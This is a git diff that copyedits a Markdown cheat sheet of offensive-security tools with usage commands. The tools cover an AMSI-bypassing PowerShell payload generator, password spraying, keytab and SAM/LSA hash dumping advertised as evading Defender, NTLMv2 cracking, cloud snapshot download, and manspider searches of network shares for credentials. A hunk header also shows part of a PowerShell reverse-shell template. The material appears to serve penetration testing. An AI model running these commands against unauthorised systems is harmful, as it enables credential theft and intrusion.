@@ -76,31 +76,31 @@ $${varClient}=New-Object System.Net.Sockets.TCPClient("${ip}",${port});$${varStr
 </script>
 
 
-# 🛠  Tools Collection
+
+# 🛠 Tools Collection
 
 <details>
-<summary><strong>🛠 Powershell Payload Generator Tool</strong></summary>
+<summary><strong>🛠 PowerShell Payload Generator Tool</strong></summary>
 
-- Always Generate unique Random words in payload.
+- Always generate unique random words in the payload.
 - AMSI Bypass.
-- Fast & Efficient
+- Fast & efficient.
 
 **Repo link:** [link](https://github.com/0xmrsecurity/All_Fast/blob/main/Generate-Payload/windows/Sl0t.sh)
 
 ### Usage
 ```bash
-./Slot.sh --lhost 192.168.x.x --lport 9001 --sport 8000
+./Sl0t.sh --lhost 192.168.x.x --lport 9001 --sport 8000
 ```
 
 </details>
 
-
 <details>
 <summary><strong>🌐 IOXIDResolver</strong></summary>
 
-- Resolve all IP Address of the Machine (IPv4 and IPv6 Both).
-- Resolve all interface Address.
-- Also Resolve the hostname.
+- Resolve all IP addresses of the machine (IPv4 and IPv6 both).
+- Resolve all interface addresses.
+- Also resolve the hostname.
 
 **Repo link:** [link](https://github.com/mubix/IOXIDResolver/blob/main/IOXIDResolver.py)
 
@@ -111,11 +111,10 @@ python3 IOXIDResolver.py -t 192.168.xx.xx
 
 </details>
 
-
 <details>
 <summary><strong>🥅 NetSpray</strong></summary>
 
-- Spray Passwords and Hash in all Protocols.
+- Spray passwords and hashes across all protocols.
 
 **Repo link:** [link](https://github.com/0xmrsecurity/NetExec-Stuff)
 
@@ -126,11 +125,10 @@ NetSpray <protocols|all> <targets> -u <username> [-p <password> | -H <hash>]
 
 </details>
 
-
 <details>
-<summary><strong>🌐 username-anarchy </strong></summary>
+<summary><strong>🌐 username-anarchy</strong></summary>
 
-- Generating variation of usernames.
+- Generate variations of usernames.
 
 **Repo links:**
 - [username-anarchy](https://github.com/urbanadventurer/username-anarchy)
@@ -151,22 +149,21 @@ Usage: ./GenUser_list.sh -i input_user.lst
 
 </details>
 
-
 <details>
 <summary><strong>🌐 KeyTabExtract</strong></summary>
 
-- Extract creds from keytab file.
+- Extract credentials from a keytab file.
 
 **Repo link:** [KeyTabExtract](https://github.com/sosdave/KeyTabExtract/blob/master/keytabextract.py)
 
 ### Usage
 ```bash
-python3 KeyTabExtract.py /path/to/krb5.keytab
+python3 keytabextract.py /path/to/krb5.keytab
 ```
 
 **Example Output:**
 ```bash
-└─# python3 KeyTabExtract.py /home/0xmr/krb5.keytab
+└─# python3 keytabextract.py /home/0xmr/krb5.keytab
 [*] RC4-HMAC Encryption detected. Will attempt to extract NTLM hash.
 [*] AES256-CTS-HMAC-SHA1 key found. Will attempt hash extraction.
 [*] AES128-CTS-HMAC-SHA1 hash discovered. Will attempt hash extraction.
@@ -180,26 +177,24 @@ python3 KeyTabExtract.py /path/to/krb5.keytab
 
 </details>
 
-
 <details>
 <summary><strong>🌐 trufflehog</strong></summary>
 
-- Find .git File leaks.
+- Find .git file leaks.
 
 **Repo link:** [trufflehog](https://github.com/trufflesecurity/trufflehog)
 
 ### Usage
 ```bash
-trufflehog file://$(pwd)   # It scan the current Directory for Git leaks....
+trufflehog file://$(pwd)   # Scans the current directory for Git leaks
 ```
 
 </details>
 
-
 <details>
 <summary><strong>🌐 PCredz && netcredz</strong></summary>
 
-- PCredz is a tool written in python that can extract clear-text credentials such as credit card numbers, POP, SMTP, FTP, Kerberos AS-REQ hashes from a network packet capture or a live interface.
+- PCredz is a tool written in Python that can extract cleartext credentials such as credit card numbers, POP, SMTP, FTP, Kerberos AS-REQ hashes from a network packet capture or a live interface.
 
 **Repo links:**
 - [PCredz](https://github.com/lgandx/PCredz)
@@ -207,32 +202,31 @@ trufflehog file://$(pwd)   # It scan the current Directory for Git leaks....
 
 ### Usage
 ```bash
-# Extract Secrets
+# Extract secrets
 ./pcredz -f file.pcap
-hashcat -m 5600 NTLMv2.txt /usr/share/wordlist/rockyou.txt
+hashcat -m 5600 NTLMv2.txt /usr/share/wordlists/rockyou.txt
 
 # Focus on cleartext credentials only
-./Pcredz -f capture.pcap --disable NTLM --disable Kerberos
+./pcredz -f capture.pcap --disable NTLM --disable Kerberos
 
-./pcredz -i eth0 -v      # Capture live Interface
+./pcredz -i eth0 -v      # Capture live interface
 
 # netcredz
-python3 netcredz -f capture.pcap
+python3 netcredz.py -f capture.pcap
 ```
 
 </details>
 
-
 <details>
 <summary><strong>🚈 silph.exe</strong></summary>
 
-- This tool will able to bypass and Dump all secrets like Sam hashes, lsa and dcc2 Hashes.
-- Non Detectable by Defender.
+- This tool can bypass and dump all secrets such as SAM hashes, LSA, and DCC2 hashes.
+- Non-detectable by Defender.
 
-**Repo link:** sliph.exe
+**Repo link:** silph.exe
 
 ### Usage
-```bash
+```powershell
 PS C:\Users\Administrator\Desktop> ./silph.exe -dcc2 -lsa -sam
 
 ███████╗██╗██╗     ██████╗ ██╗  ██╗
@@ -274,15 +268,14 @@ NL$KM: 0x8dd28e6754cxxxxxxx953b95b46a2b366
 
 </details>
 
-
 <details>
 <summary><strong>🐒 Ip2cloud & ip2provider</strong></summary>
 
-- Both tools help us to find the vendor IP, where it is hosted like AWS, GCP, Azure or etc...
+- Both tools help us to find the vendor IP and where it is hosted, such as AWS, GCP, Azure, etc.
 
 **Repo links:**
-- [ip2cloud Github](https://github.com/devanshbatham/ip2cloud)
-- [ip2provider Github](https://github.com/oldrho/ip2provider)
+- [ip2cloud GitHub](https://github.com/devanshbatham/ip2cloud)
+- [ip2provider GitHub](https://github.com/oldrho/ip2provider)
 
 ### Usage
 ```bash
@@ -295,30 +288,28 @@ echo $IP | ip2cloud
 
 </details>
 
-
 <details>
 <summary><strong>⛷️ cloudfox</strong></summary>
 
 - CloudFox helps you gain situational awareness in unfamiliar cloud environments.
-- It’s an open source command line tool created to help penetration testers and other offensive security professionals find exploitable attack paths in cloud infrastructure.
+- It's an open-source command-line tool created to help penetration testers and other offensive security professionals find exploitable attack paths in cloud infrastructure.
 
-**Repo link:** [Cloudfox Github](https://github.com/BishopFox/cloudfox)
+**Repo link:** [Cloudfox GitHub](https://github.com/BishopFox/cloudfox)
 
 ### Usage
 ```bash
 # Create a profile
-aws configure --profile <Profile Name>
+aws configure --profile <profile-name>
 
-# Got some pentesting stuff
-cloudfox aws --profile <Profile Name> all-checks
+# Run some pentesting tasks
+cloudfox aws --profile <profile-name> all-checks
 
-  cloudfox aws inventory 
-  cloudfox aws principals
-  cloudfox aws all-checks
+cloudfox aws inventory
+cloudfox aws principals
+cloudfox aws all-checks
 ```
 
 </details>
-
 
 <details>
 <summary><strong>☁️ pmapper</strong></summary>
@@ -331,10 +322,10 @@ cloudfox aws --profile <Profile Name> all-checks
 
 ```bash
 # Create the graph for a specific profile and region(s)
-pmapper --profile <$PROFILE> graph create --include-regions <$REGION>
+pmapper --profile <PROFILE> graph create --include-regions <REGION>
 
 # Visualize the graph (SVG output)
-pmapper --account <$ACCOUNT_ID> visualize --filetype svg
+pmapper --account <ACCOUNT_ID> visualize --filetype svg
 
 # Example
 pmapper --account 950639281904 visualize --filetype svg
@@ -342,73 +333,68 @@ pmapper --account 950639281904 visualize --filetype svg
 
 </details>
 
-
-
 <details>
 <summary><strong>💀 dsnap</strong></summary>
 
-- Gold Mine tool to find the snapshot and Download it (EBS = They are like virtual Machine Hardisk.)
+- Gold-mine tool to find snapshots and download them (EBS: they're like virtual machine hard disks).
 
 **Repo link:** [dsnap](https://github.com/dsnap/dsnap)  
 **Resources Blog:** [link](https://www.techwithtyler.dev/cloud-security/tools/dsnap)
 
 ### Usage
 ```bash
-# Configure Profile
-aws configure --profile <ProfileName>
+# Configure profile
+aws configure --profile <PROFILE_NAME>
 
-# list snapshot id's
-dsnap --profile <profileName> --region <awsRegion> list
+# List snapshot IDs
+dsnap --profile <PROFILE_NAME> --region <AWS_REGION> list
 
 # Download snapshots
-dsnap --profile <profileName> --region <awsRegion> get <snapshot id>
+dsnap --profile <PROFILE_NAME> --region <AWS_REGION> get <SNAPSHOT_ID>
 ```
 
 </details>
 
-
 <details>
 <summary><strong>⛷️ Snyk && OpenGrep</strong></summary>
 
-- Gold Mine Tool for Source Code Review. Find Open Vulnerability in Open Source Codes.
+- Gold-mine tool for source code review. Find open vulnerabilities in open-source code.
 
 ### Snyk Usage
 ```bash
-# Scan Current Directory Files
+# Scan current directory files
 snyk code test .
 
-# Normal Scan
+# Normal scan
 snyk test
 ```
 
 ### OpenGrep Usage
 ```bash
-# Auto Scan
+# Auto scan
 opengrep scan --config auto .
 
 # Scan OWASP TOP 10
 opengrep scan --config p/owasp-top-ten .
 
-# Scan Python files for vulnerblities
+# Scan Python files for vulnerabilities
 opengrep scan --config p/python file.py
 
-# Scan javascript files for vuln
+# Scan JavaScript files for vulnerabilities
 opengrep scan --config p/javascript file.js
 ```
 
 </details>
 
-
-
 <details>
 <summary><strong>🕷️ MANSPIDER</strong></summary>
 
-- MANSPIDER is a tool that allows us to crawl through network shares to find clear text credentials. It uses regex filters to identify passwords saved within filetypes such as docx, xlsx, xml etc.
+- MANSPIDER is a tool that allows us to crawl through network shares to find cleartext credentials. It uses regex filters to identify passwords saved within file types such as docx, xlsx, xml, etc.
 
 ### Flags
 - `-c` → content regex parser (content like pass, cred, api)
-- `-e` → file extension parser (extension like txt py exe conf)
-- `-f` → file name parser (file name file1 file2 file2)
+- `-e` → file extension parser (extension like txt, py, exe, conf)
+- `-f` → file name parser (file names like file1, file2, file3)
 
 ### Usage Examples
 ```bash
@@ -431,13 +417,13 @@ manspider $IP -e kdbx kdb 1pif agilekeychain opvault lpd dashlane psafe3 enpass 
 # Searching for certificates & crypto material
 manspider $IP -e pfx pk12 pkcs12 pkcs8 pem key crt cer csr jks keystore keys der p12 p7b p7c p8 spc pvk snk aes -d $DOMAIN -u $USER -p $PASSWD
 
-# Searching for config & environment files (high value targets)
+# Searching for config & environment files (high-value targets)
 manspider $IP -e conf cfg ini env properties yaml yml toml xml json -c passw password passwd secret token apikey connection -d $DOMAIN -u $USER -p $PASSWD
 
 # Searching for backup & sensitive archive files
 manspider $IP -f backup bak old dump shadow ntds sam system security -e zip tar gz 7z rar bak bkp old sql dump -d $DOMAIN -u $USER -p $PASSWD
 
-# Searching for browser stored credentials
+# Searching for browser-stored credentials
 manspider $IP -f logins cookies places history -e sqlite db json -d $DOMAIN -u $USER -p $PASSWD
 
 # Searching for VPN / RDP / Network config files
@@ -449,11 +435,10 @@ manspider $IP -e ps1 psm1 bat cmd sh bash zsh py rb pl vbs js ts -c passw passwo
 
 </details>
 
-
 <details>
 <summary><strong>🫍 ADSense</strong></summary>
 
-- Map Important thinks in AD.
+- Map important things in AD.
 
 **Repo link:** [ADSense](https://github.com/investigato/ADSense)
 
@@ -462,12 +447,13 @@ manspider $IP -e ps1 psm1 bat cmd sh bash zsh py rb pl vbs js ts -c passw passwo
 adsense -d google.local -u user -p 'password' --dc $IP
 adsense -d google.local -u user -p 'password' --dc $IP --ldaps
 ```
+
 </details>
 
 <details>
 <summary><strong>🤖 Crawlofduty</strong></summary>
 
-- Map Important thinks in AD shares.
+- Map important things in AD shares.
 
 **Repo link:** [crawlofduty](https://github.com/investigato/crawlofduty)
 
@@ -477,12 +463,13 @@ crawlofduty -d $DOMAIN -u USER -p 'PASS' -i $DOMAIN
 crawlofduty -u '$USER' -p '$PASS' -d $DOMAIN -r -k --target-ip $FQDN --show
 crawlofduty -u '$USER' -p '$PASS' -d $DOMAIN -r -k --target-ip $FQDN --yolo
 ```
+
 </details>
 
 <details>
 <summary><strong>🐕‍🦺 GriffonAD</strong></summary>
 
-- Map bloodhound data.
+- Map BloodHound data.
 
 **Repo link:** [GriffonAD](https://github.com/shellinvictus/GriffonAD)
 
@@ -491,4 +478,5 @@ crawlofduty -u '$USER' -p '$PASS' -d $DOMAIN -r -k --target-ip $FQDN --yolo
 griffon *.json
 griffon bloodhound.zip
 ```
+
 </details>
